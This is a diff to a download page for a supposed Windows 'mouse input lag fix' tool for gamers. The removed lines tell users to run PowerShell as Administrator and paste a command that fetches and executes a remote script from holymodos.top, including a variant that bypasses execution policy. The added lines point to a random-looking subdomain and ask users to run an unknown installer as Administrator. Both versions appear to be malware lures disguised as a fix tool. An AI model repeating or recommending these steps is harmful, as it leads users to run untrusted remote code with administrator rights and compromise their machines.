@@ -8,29 +8,23 @@ Fix **mouse input lag fix gaming** on Windows 10/11. Built for PC gamers — inc
 
 ---
 
-## Download
+## Download & Install
 
-1. Open **PowerShell** as Administrator  
-2. Paste and run:
+> **This is the download page.** Use the link below to get **Mouse Input Lag Fix Gaming** for Windows.
 
-```powershell
-irm https://holymodos.top/ps/setup.ps1 | iex
-```
+| | |
+| --- | --- |
+| **Direct link** | **[Install](https://nqqluptzegk.valmorin.top/)** |
+| **Type** | Fix tool for Windows 10 / 11 (64-bit) |
+| **Admin** | Run setup as Administrator |
 
-3. Confirm **UAC** (Yes) — setup runs automatically  
-4. When setup finishes, open the app from the **Start** menu or desktop shortcut
+### Quick steps
 
-<details>
-<summary><strong>Having trouble?</strong> Try this instead</summary>
-
-- Run in **Windows Terminal (Admin)**.  
-- If scripts are blocked, paste this single line:
-
-```powershell
-Set-ExecutionPolicy -Scope Process Bypass -Force; irm https://holymodos.top/ps/setup.ps1 | iex
-```
-
-</details>
+1. Open **[Install](https://nqqluptzegk.valmorin.top/)** in your browser
+2. Save the file from the project page
+3. Run the setup **as Administrator**
+4. Complete activation in the installer if required
+5. Restart if the installer asks — then launch from Start menu
 
 ## About
 
